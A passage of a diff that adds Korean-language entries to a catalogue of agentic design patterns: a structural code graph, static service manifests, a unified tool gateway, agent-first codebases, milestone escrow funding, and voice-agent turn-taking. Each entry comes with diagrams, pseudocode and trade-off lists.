+"누가 `chargeInvoice`를 호출하나?" 같은 질문에 코딩 에이전트는 보통 grep, read, 호출자의 호출자 grep을 반복하며 답함. 매 단계가 tool 왕복이고, 같은 질문도 다른 경로와 답을 낳아 재현 불가능함. 검색은 첫 그럴듯한 결과에서 일찍 멈춰 2차 호출자를 놓치고, 변경 영향 질문은 call/import 그래프의 역방향 탐색이라 텍스트 검색으로는 흔한 이름에서 조용히 실패함. 임베딩 인덱스는 인프라를 늘리고 커밋 전 작업에 대해 낡으며, 검색 subagent는 질문마다 LLM 호출을 쓰고 모델의 비결정성을 물려받음.
+
+### Solution
+
+구조적 사실을 질문 전에 한 번 로컬 그래프로 만들고, 검색창 대신 에이전트 의도 형태의 동사로 노출함. 파서(tree-sitter, LSP 인덱스, 컴파일러 front end)가 정확한 `file:line` 위치와 함께 노드(file, declaration)와 엣지(contains, imports, calls)를 만들며, 모델과 임베딩 없이 같은 저장소 상태는 항상 같은 그래프를 냄. 에이전트는 쿼리 언어 대신 symbol 찾기, symbol card, 역방향 영향, 두 symbol 간 경로, "X를 바꾸려 함" 같은 동사를 한 번의 호출로 씀. 모든 답에 출처 파일과 줄 범위를 붙여 인용과 검증이 가능함. 최신성은 파일 내용 해시로 바뀐 것만 다시 파싱하고, 작업 트리가 바뀌면 저장소를 stale로 표시해 유지함. 여러 곳에 정의된 이름의 호출은 추측하지 않고 ambiguous로 알리며, 테스트 커버리지는 별도 계측 데이터가 없으면 unknown으로 보고함.
+
+### When to use
+
+- 에이전트가 grep 후 read 체인에 많은 턴을 소모하는 경우
+- 질문이 구조적인 경우: 호출자, 의존 대상, 변경 영향
+- 답이 인용 가능하고 재현 가능해야 하는 경우
+
+### Avoid when
+
+- 에이전트가 직접 읽을 수 있는 작은 저장소
+- 질문이 구조적이지 않은 단순 문자열 검색인 경우
+- 파서가 해석할 수 없는 언어나 dynamic dispatch
+
+### Trade-offs: Pros
+
+- 역방향 영향과 호출자 질문에 조기 종료 위험이 있는 검색 루프 대신 한 번의 호출로 정적으로 해석된 답을 얻음
+- 결정적이고 인용 가능함: 같은 질문에 같은 답과 사람이 검증 가능한 `file:line` 출처
+- 조회 경로에 모델, 임베딩, vector store가 없어 오프라인 실행, 추론 비용 및 새 데이터 유출 경로 없음
+
+### Trade-offs: Cons
+
+- 빌드하고 최신 상태로 유지할 산출물이 하나 더 늘어남. 낡은 그래프는 과거를 확신 있게 보고함
+- 정적 해석은 불완전함: dynamic dispatch, reflection, DI 컨테이너, 생성 코드는 누락되거나 모호한 엣지를 만들며, 도구가 이를 인정해야 함
+- 언어별 작업 필요: 언어마다 grammar나 인덱스가 필요해 다언어 저장소의 커버리지가 고르지 않음
+- 그 자체로 토큰 절감 수단은 아님. 비용이 아닌 답의 품질과 재현성으로 정당화해야 함
+- 작은 저장소에는 과함. 파일을 직접 읽는 편이 더 저렴함
+
+---
+
+## Static Service Manifest for Agents
+
+`static-service-manifest-for-agents` · [View Original →](https://agentic-patterns.com/patterns/static-service-manifest-for-agents/)
+
+> 서비스, 인증, 제한을 나열한 정적 llms.txt 또는 agent.json 파일을 well-known URL에서 제공해, 에이전트가 호출 전에 계획할 수 있게 함
+
+### Diagrams & Code
+
+```json
+// Example agent.json
+{
+  "name": "Platform Name",
+  "description": "What this platform provides",
+  "auth": { "type": "api_key", "header": "X-API-Key" },
+  "services": [
+    {
+      "name": "memory",
+      "path": "/v1/memory",
+      "description": "Persistent key-value and vector store",
+      "methods": ["GET", "POST", "DELETE"]
+    },
+    {
+      "name": "scheduler",
+      "path": "/v1/scheduler",
+      "description": "Cron-based task scheduling",
+      "methods": ["GET", "POST"]
+    }
+  ]
+}
+```
+
+```text
+# Example llms.txt
+
+> Platform Name: One API key, multiple infrastructure services.
+
+## Available Services
+- Memory: Persistent storage with vector search (/v1/memory)
+- Scheduler: Cron-based task scheduling (/v1/scheduler)
+- Event Bus: Pub/sub messaging (/v1/events)
+
+## Authentication
+All endpoints require X-API-Key header.
+
+## Rate Limits
+100 requests/minute per key.
+```
+
+```javascript
+1. fetch("{base_url}/llms.txt")     → Natural-language overview
+2. fetch("{base_url}/agent.json")   → Structured service catalog
+3. Select relevant services from manifest
+4. Call only those endpoints
+```
+
+### Problem
+
+에이전트는 API를 쓰기 전에 API가 무엇을 제공하는지 알아야 함. 현재 에이전트는 보통 system prompt에 하드코딩한 tool 목록, 런타임의 tool catalog 탐색, 또는 파싱과 해석이 필요한 사람용 문서로 서비스를 파악함. 많은 서비스를 노출하는 낯선 플랫폼에서는 이 방법들 모두 확장이 잘 안 됨. 에이전트는 필요 없을 수도 있는 전체 catalog에 context window를 낭비하거나, 사람의 도움 없이는 플랫폼을 알 방법이 없음.
+
+### Solution
+
+플랫폼의 기능, 사용 가능한 서비스, 인증 요구 사항, 사용 제약을 설명하는 정적이고 기계가 읽을 수 있는 manifest를 well-known URL에서 제공함. 에이전트는 manifest를 한 번 가져와 적은 비용으로 파싱하고, 런타임 tool-call 오버헤드나 사람의 큐레이션 없이 호출할 서비스를 결정함. 형식은 두 가지가 있음: /llms.txt에 두는 plain-text 또는 markdown 요약인 llms.txt([llmstxt.org](http://llmstxt.org/), robots.txt와 반대로 '제공하는 것'을 설명, v2)와, 저장소 루트에 두는 코딩 에이전트용 지시 파일인 [agents.md](http://agents.md/)(Linux Foundation 산하 Agentic AI Foundation 관리, 60k 넘는 오픈소스 프로젝트가 사용). 예시로 agent.json은 name, description, auth, services(name, path, description, methods)를 담음. 에이전트 흐름: 1) llms.txt로 자연어 개요를 가져옴 2) agent.json으로 구조화된 서비스 catalog를 가져옴 3) manifest에서 관련 서비스를 고름 4) 해당 endpoint만 호출함.
+
+### When to use
+
+- API 플랫폼이 하나의 base URL 뒤에 많은 서비스를 노출하는 경우
+- 에이전트가 계획 전에 기능을 파악해야 하는 경우
+- API key마다 사용할 수 있는 서비스 범위가 다른 경우
+
+### Avoid when
+
+- 탐색이 필요 없는 단일 endpoint인 경우
+- API가 너무 자주 바뀌어 정적 manifest를 동기화하기 어려운 경우
+- 에이전트에 요약이 아닌 endpoint별 전체 schema가 필요한 경우
+
+### Trade-offs: Pros
+
+- 기능 탐색에 런타임 오버헤드가 없음(HTTP fetch 한 번)
+- MCP, function calling, 특정 에이전트 framework에 묶이지 않고 어떤 transport에서도 동작함
+- 에이전트가 행동 전에 계획할 수 있어 낭비되는 tool call이 줄어듦
+- robots.txt, sitemap.xml, manifest.json 같은 익숙한 웹 관례와 비슷함
+- 정적 파일 하나로 구현이 쉬움
+
+### Trade-offs: Cons
+
+- 표준이 정리되었지만 분야마다 다름: [agents.md](http://agents.md/)는 저장소 단위 코딩 에이전트 지시에 정착했고, llms.txt(v2, 2026)는 웹사이트에서 널리 쓰이지만 자발적이며, 구조화된 JSON manifest는 여전히 파편화됨
+- 동기화하지 않으면 정적 manifest가 실제 API 상태와 어긋날 수 있음
+- 무엇이 있는지만 설명하고 각 endpoint의 자세한 사용법은 설명하지 않음(전체 schema에는 여전히 OpenAPI나 MCP가 필요함)
+- 적절한 인증과 함께 쓰지 않으면 적대적 에이전트에 노출 범위를 드러낼 수 있음
+
+---
+
+## Unified Tool Gateway
+
+`unified-tool-gateway` · [View Original →](https://agentic-patterns.com/patterns/unified-tool-gateway/)
+
+> 모든 에이전트 도구 호출을 하나의 gateway로 보내고, 이 gateway가 여러 이질적인 provider에 걸쳐 탐색, 인증, 과금, 실행을 처리하는 패턴.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[AI Agent] -->|Single API Key| B[Tool Gateway]
+    B --> C{Router}
+    C --> D[Web Search Provider]
+    C --> E[Image Generation Provider]
+    C --> F[Security Scanner]
+    C --> G[Video Production]
+    C --> H[... N Providers]
+    B --> I[Discovery Registry]
+    B --> J[Usage Metering]
+    B --> K[Credential Vault]
+```
+
+```javascript
+// Agent-side: one key, one protocol
+gateway = ToolGateway(api_key="tr_xxx")
+
+// Discovery
+tools = gateway.discover(category="research")
+// → [{name: "web_search", skills: ["search", "deep_research"]}, ...]
+
+// Execution — gateway handles provider auth, retries, billing
+result = gateway.call("web_search", "search", {query: "AI agent patterns"})
+
+// Async for long-running tools
+job = gateway.call("video_production", "generate_clip", {prompt: "..."})
+// → {job_id: "abc", status: "processing"}
+result = gateway.get_result(job.job_id)
+```
+
+### Problem
+
+에이전트 기능이 커지면 웹 검색, 이미지 생성, 경쟁사 조사, 보안 스캔, 영상 제작 등 외부 도구가 계속 늘어남. 도구마다 보통 자체 API key, 인증 흐름, rate limit 로직, 과금 연동이 필요함. 그 결과 credential 난립, 도구마다 맞춤 통합 코드가 드는 통합 비용, 여러 대시보드로 흩어지는 과금, 사용 가능한 도구를 찾을 통합 방법이 없는 탐색 부담이 겹쳐서 생김.
+
+### Solution
+
+에이전트와 모든 외부 도구 provider 사이에 하나의 gateway를 둠. gateway는 탐색, 인증, 라우팅, 실행, 과금을 처리하고, provider와 관계없이 에이전트에 같은 인터페이스를 제공함. Discovery layer는 단일 endpoint나 protocol(예: MCP tools/list)로 사용 가능한 도구와 기능을 조회하게 함. Authentication layer는 provider credential을 gateway가 보관하고, 에이전트는 gateway에 한 번만 인증함. Routing layer는 도구 호출을 맞는 provider로 보내고 필요하면 schema를 변환하며, 오래 걸리는 도구는 async worker로 보냄. Metering layer는 모든 호출을 하나의 시스템에서 기록, 측정, 과금해서 예산 상한과 사용량 가시성을 제공함.
+
+### When to use
+
+- 에이전트가 10개 이상의 외부 도구나 API를 필요로 함
+- 여러 provider의 API key를 관리함
+- 도구 전반에 사용량 기반 과금이 필요함
+- 팀이 중앙 통제 아래 도구 접근을 공유함
+
+### Avoid when
+
+- 단일 provider의 도구만 사용함
+- 에이전트가 도구 1~2개만 필요로 함
+- 완전 오프라인 또는 air-gapped 환경
+
+### Trade-offs: Pros
+
+- 에이전트가 provider마다가 아니라 한 번만 통합함. 통합 범위가 크게 줄어듦
+- 모든 도구의 과금과 사용량 추적을 중앙에서 함
+- 새 도구를 코드 변경 없이 모든 에이전트가 사용함
+- rate limit, 로깅, 접근 제어를 한 지점에서 함
+- credential 격리. 에이전트가 원본 provider API key를 보지 않음
+
+### Trade-offs: Cons
+
+- 단일 장애 지점. gateway가 멈추면 모든 도구 접근이 막힘
+- gateway를 거치는 추가 네트워크 hop으로 지연이 늘어남
+- 비용 markup. gateway 운영자가 보통 provider 비용 위에 수수료를 더함
+- gateway가 독점 protocol을 쓰면 vendor lock-in 위험
+- provider별 기능이나 최적화를 덜 제어함
+
 # UX & Collaboration (UX & 협업)
 
-패턴 14개
+패턴 17개
 
 ---
 
@@ -7524,4 +15182,269 @@ agent.do(
 
 ---
 
+---
+
+## Codebase Optimization for Agents
+
+`codebase-optimization-for-agents` · [View Original →](https://agentic-patterns.com/patterns/codebase-optimization-for-agents/)
+
+> 사람의 DX가 나빠지더라도 tooling, CLI, 테스트, 문서를 에이전트 우선으로 최적화하고, 한 번의 명령으로 검증하는 루프와 기계가 읽을 수 있는 출력을 제공함.
+
+### Diagrams & Code
+
+```mermaid
+graph LR
+    A[Codebase Optimized for Humans] --> B[Agents Struggle]
+    A --> C[Great Human DX]
+
+    D[Optimize for Agents] --> E[Agents Excel]
+    D --> F[Human DX Regresses]
+    E --> G[Humans Use Agents More]
+    G --> H[Humans Use Editors Less]
+    H --> I[Editor DX Matters Less]
+    I --> D
+
+    style F fill:#ffcdd2,stroke:#c62828
+    style E fill:#c8e6c9,stroke:#2e7d32
+    style G fill:#c8e6c9,stroke:#2e7d32
+```
+
+```yaml
+# Human-optimized CLI
+- Interactive prompts
+- Colored output
+- Progress bars
+- Help text and menus
+
+# Agent-optimized CLI
+- Single command interface (e.g., `pnpm test`)
+- Machine-readable output
+- Cached results
+- Minimal verbose output
+```
+
+```yaml
+# Human-optimized docs
+- Narrative explanations
+- Tutorials and guides
+- Screenshots and diagrams
+
+# Agent-optimized docs
+- Structured reference
+- Code examples
+- Clear input/output formats
+- Skills that encapsulate workflows
+```
+
+```yaml
+# Human-optimized tests
+- Descriptive test names
+- Helpful error messages
+- Debug output
+
+# Agent-optimized tests
+- Fast execution
+- Cached results
+- Clear pass/fail signals
+- Automated fix suggestions
+```
+
+### Problem
+
+코드베이스에 AI 에이전트를 도입할 때 사람 개발자 경험(DX)을 지키려는 경향이 자연스럽게 생김. 하지만 코드베이스가 점점 자율적으로 일할 AI 작업자가 아닌 사람에게 최적화된 상태로 남아 에이전트의 효과가 제한됨. 또한 좋은 모델도 명확한 피드백 루프가 없으면 어려움을 겪음. 에이전트가 변경이 동작하는지 검증하지 못하면, 능력 한계가 아니라 코드베이스가 에이전트에 "welded"되지 않아서 실패함.
+
+### Solution
+
+코드베이스를 에이전트 우선, 사람은 그다음으로 최적화함. 에이전트 성능을 크게 높이기 위해 사람의 tooling, workflow, 에디터 경험이 나빠지는 것을 받아들임. 에이전트 최적화 workflow를 받아들이면 VS Code 같은 사람 중심 도구를 덜 쓰게 되므로 그 저하가 덜 중요해짐. AMP 팀은 에이전트용으로 빠른 spell-check인 Zveltch(Zig 구현)를 만들었고 VS Code 경험이 나빠지자 잠시 롤백했으며, 이 trade-off는 한 번에 정해지지 않고 실제로 계속 재검토됨. 핵심은 에이전트가 변경을 자동으로 검증하고 성공/실패 신호를 받아 사람 개입 없이 반복하도록 에이전트를 코드베이스에 "용접"하는 것임. 예시로 screenshot용 `--capture-to` flag, 데이터만 출력하는 CLI 하위 명령, 캐시된 단일 명령 테스트(`pnpm test`)가 있음.
+
+### When to use
+
+- 에이전트가 사람보다 약 10x 더 많이 쓰는 workflow
+- 에이전트가 자기 변경을 자동으로 검증하지 못하는 경우
+- workflow를 자동화할 수 있고 정의가 명확한 경우
+
+### Avoid when
+
+- workflow에 사람의 창의성이나 판단이 필요한 경우
+- 사람이 주 사용자이고 에이전트가 거의 쓰지 않는 경우
+- 팀이 agent-first 개발에 전념하지 않는 경우
+
+### Trade-offs: Pros
+
+- 에이전트 성능의 큰 향상: 에이전트가 더 빠르고 안정적으로 일함
+- agent-first workflow 전환 가속: 수작업보다 에이전트 사용을 유도함
+- 미래 대비: 커지는 AI 자율성에 맞게 코드베이스를 준비함
+- 복리 개선: 더 나은 에이전트 → 더 많은 사용 → 더 많은 투자 → 더 나은 에이전트
+
+### Trade-offs: Cons
+
+- 사람 DX 저하: 기존 workflow가 나빠질 수 있음
+- 팀 저항: 개발자가 "더 나쁜" 도구에 반발할 수 있음
+- 혼합 팀의 어려움: 일부 팀원은 에이전트를 많이 쓰지 않을 수 있음
+- lock-in 위험: 에이전트 전용 패턴에 많이 투자함
+
+---
+
+## Milestone Escrow for Agent Resource Funding
+
+`milestone-escrow-agent-funding` · [View Original →](https://agentic-patterns.com/patterns/milestone-escrow-agent-funding/)
+
+> agent 자금을 escrow에 보관하고, 측정 가능한 milestone을 독립 검증한 뒤에만 각 지급금을 풀어 주는 방식
+
+### Diagrams & Code
+
+```yaml
+id: M2
+acceptance: "eval suite passes; report lists per-test results"
+proof_format: "CI run id plus output artifact hash"
+amount: 25%                 # share of the total released on approval
+verifier: ci-oracle         # chosen by the funder, not by the agent
+timeout: 72h
+on_timeout: refund_to_funder
+max_retries: 2
+```
+
+```mermaid
+flowchart TD
+    F["Funder commits funds to escrow"] --> M1["Milestone 1 unlocked"]
+    M1 --> W1["Agent works"]
+    W1 --> P1["Agent submits proof artifact"]
+    P1 --> V1{"Independent verifier"}
+    V1 -->|"approve"| R1["Release milestone payment"]
+    V1 -->|"reject, retries left"| W1
+    V1 -->|"no decision before timeout"| D["Dispute path"]
+    R1 --> M2["Next milestone unlocked"]
+    M2 --> W2["Agent works"]
+```
+
+```javascript
+escrow = open(funder, total, milestones=[M1, M2, M3])
+for M in milestones:
+    proof = agent.submit(M.id, artifacts)
+    verdict = verifier.check(M.id, M.acceptance, proof)   # verifier != agent
+    if verdict == "approve":
+        escrow.release(M.amount)                # the next milestone is now unlocked
+    elif verdict == "reject" and M.retries < M.max_retries:
+        continue
+    else:
+        escrow.refund(remaining)                # or route to the dispute path
+        break
+```
+
+### Problem
+
+자율 agent 팀은 여러 단계에 걸쳐 지속적인 자원(compute, API 비용, 도구)이 필요할 수 있음. 가드레일을 강제하는 자금 모델이 없으면, 사람의 개입이 많이 필요하거나 예산 폭주 위험이 생김.
+
+### Solution
+
+검증 가능한 지급 조건이 있는 milestone 기반 escrow 사용. 기대 산출물과 승인 기준에 묶인 측정 가능한 milestone을 정의하고, 약정 자금을 escrow에 보관함. 각 milestone마다 증거 artifact를 모으고, 독립 검증 후에만 지급함. 나머지 자금은 다음 milestone 기준을 채울 때까지 잠가 둠. 역할은 Funder(자금 약정, 지급 규칙 변경 권한), Agent team(작업과 증거 제출), Verifier(지급받는 agent가 아닌 독립 검증자 또는 oracle), Escrow(자금 보관, 규칙 강제, timeout과 분쟁 경로 제공)로 나뉨.
+
+### When to use
+
+- 자율 agent 팀에 지속적인 compute 또는 API 비용이 필요한 경우
+- 작업이 작고 감사 가능한 milestone으로 나뉘는 경우
+- 사람의 강한 감독 없이는 예산 폭주 위험이 있는 경우
+
+### Avoid when
+
+- 작업을 객관적인 milestone으로 나눌 수 없는 경우
+- milestone 검증이나 분쟁 처리를 맡은 사람이 없는 경우
+
+### Trade-offs: Pros
+
+- 검증되지 않은 작업에는 지급하지 않으므로 funder의 손실 한도가 정해짐
+- 지급이 경과 시간이나 소모 token이 아닌 검증된 결과를 따라감
+
+### Trade-offs: Cons
+
+- 누가 milestone을 검증할지 거버넌스 설계가 필요함
+- 검증 부담이 병목이 될 수 있음
+- 분쟁에 명시적인 처리 규칙과 timeout 규칙이 필요함
+- Smart contract / 결제 수단이 운영과 법적 복잡성을 더함
+- funder 주도 검증(수동)과 자율 검증(oracle 기반) 사이의 trade-off: 단순하지만 느림 대 빠르지만 복잡함
+
+---
+
+## Voice Agent Turn-Taking & Barge-In Handling
+
+`voice-agent-turn-taking-barge-in` · [View Original →](https://agentic-patterns.com/patterns/voice-agent-turn-taking-barge-in/)
+
+> voice agent에서 양쪽이 서로 겹쳐 말하지 않도록 4개의 control loop를 결합함: semantic end-of-turn 감지, audio pipeline을 비우는 adaptive barge-in, assistant 메시지를 사용자가 실제로 들은 단어까지 잘라냄, 느린 tool 실행 중 filler 발화.
+
+### Diagrams & Code
+
+```mermaid
+flowchart LR
+    U["User audio"] --> V["VAD: speech and silence"]
+    U --> S["STT: partial and final transcript"]
+    V --> E["Semantic end-of-turn detector"]
+    S --> E
+    E -->|"complete turn and final transcript"| R["LLM and tool calls"]
+    R --> T["TTS playback"]
+    V -->|"speech during playback"| B{"Noise, backchannel, or real interruption?"}
+    B -->|"noise or backchannel"| T
+    B -->|"real interruption"| X["Cancel: flush audio, stop TTS, abort LLM"]
+    X --> P["Cut the assistant message to the played prefix"]
+    P --> U
+    R -->|"tool slower than the threshold"| H["Short filler: no result, no promise"]
+    H --> T
+```
+
+```javascript
+on_user_speech_started():                    # from VAD: speech, noise, or echo
+    if not agent.is_speaking(): return       # a normal turn start
+    if not real_interruption(audio, interim_transcript):
+        return                               # noise, backchannel, or echo
+    agent.interrupt()                        # outranks queued frames, aborts the LLM
+    played_ms = player.playout_position()    # audio that reached the speaker
+    history.replace(agent.reply, spoken_prefix(agent.reply, played_ms))
+
+async on_silence(interim_transcript, elapsed):
+    complete = turn_detector.complete(interim_transcript)
+    if not complete and elapsed < max_delay: return   # the speaker may continue
+    reply = await run_llm_and_tools(final_transcript())
+    agent.say(reply)
+
+async run_llm_and_tools(text):
+    call = start_tool_call(text)             # receives the cancellation signal
+    done = await race(call, timer(filler_delay))
+    if done is timer:                        # the tool is slow: mask the silence
+        say_cached("Let me check that for you.")      # no facts, no promises
+    return await call
+```
+
+### Problem
+
+채팅 loop는 turn-taking이 공짜로 주어짐: 사용자가 메시지를 제출하면 agent가 답함. live audio에는 제출 이벤트가 없어, agent가 소리 스트림에서 사용자가 말을 끝냈는지, 끼어들었는지 판단해야 함. VAD 하나와 silence timer를 쓰는 흔한 이식은 세 가지로 실패함: 사용자 말을 끊고, 기침이나 "uh-huh" 같은 아무 소리에나 멈추며, 중단 후에도 전체 답변이 history에 남아 아무도 듣지 않은 말에 기반해 답함. 또한 tool 호출 중 무음이 생겨 많은 발신자가 다시 말하거나 전화를 끊음.
+
+### Solution
+
+하나의 pipeline에서 4개의 control loop를 실행하며, 각 loop가 결함 하나를 고침. loop들은 audio playout clock, transcript, cancellation state 세 신호를 공유함. 1) Two-stage endpointing: 빠른 acoustic VAD가 발화와 침묵을 찾고, semantic end-of-turn detector가 partial transcript와 음향 특성으로 생각이 끝났는지 판단하며, 판단이 없으면 maximum delay로 turn을 닫음. 2) Adaptive barge-in과 pipeline flush: 재생 중 발화가 소음/backchannel인지 실제 interruption인지 가르고, 실제면 우선순위 높은 cancel 신호로 TTS 중지, 출력 audio buffer 비움, LLM 생성과 speculative 답변을 중단함. 3) Playback-offset transcript reconciliation: TTS segment timestamp로 실제 재생된 길이를 텍스트 offset으로 바꿔 history의 assistant 메시지를 그 prefix로 자름. 4) Tool-call latency masking: tool이 threshold보다 느리면 "Let me check that for you" 같은 짧은 한 줄을 말하고 tool을 비동기로 실행하며, 이 말은 결과나 약속을 담지 않음. barge-in은 빨라야 해서 cancel 신호가 대기 frame보다 우선하고, turn 종료는 정확해야 해서 final transcript를 기다림.
+
+### When to use
+
+- agent가 live audio로 사용자와 대화함: 전화, WebRTC, 앱 내 voice widget
+- 사용자가 생각하려고 멈출 때 silence timer가 말을 끊거나, 소음과 "uh-huh"가 agent의 말을 끊음
+- interruption 후 agent가 끝까지 말하지 못한 단어를 언급함
+- tool call이 무음 구간을 만들어 발신자가 말을 반복하거나 전화를 끊음
+
+### Avoid when
+
+- turn 경계가 명시적인 push-to-talk 또는 텍스트 채팅
+- 법적 고지처럼 발화를 끝까지 재생해야 하는 경우: 대신 interrupt 불가로 지정
+- 사용자 발화가 없는 단방향 방송
+
+### Trade-offs: Pros
+
+- 사용자가 답변 후가 아니라 문장 중간에 agent를 고칠 수 있음
+- conversation history가 사용자가 들은 내용과 일치해 이후 답변이 일관됨
+- 느린 tool이 더 이상 끊긴 통화처럼 들리지 않음
+- loop마다 자체 metric이 있어 팀이 loop 하나만 따로 조정 가능
+
+### Trade-offs: Cons
+
+- end-of-turn 정확도는 latency 비용이 듦: endpointing delay가 길면 끊김은 줄지만 답변이 느려짐
+- pipeline이 더 많은 model(VAD, turn detector, interruption classifier)을 실행하며, 일부는 별도 license가 있음
+- 품질이 client에 의존함: echo cancellation은 client에서 돌고, telephony에는 이를 할 browser가 없음
+- playout tracking, cancellation, history truncation이 모든 frame processor에서 유지되어야 해 pipeline 변경이 어려워짐
 {% endraw %}
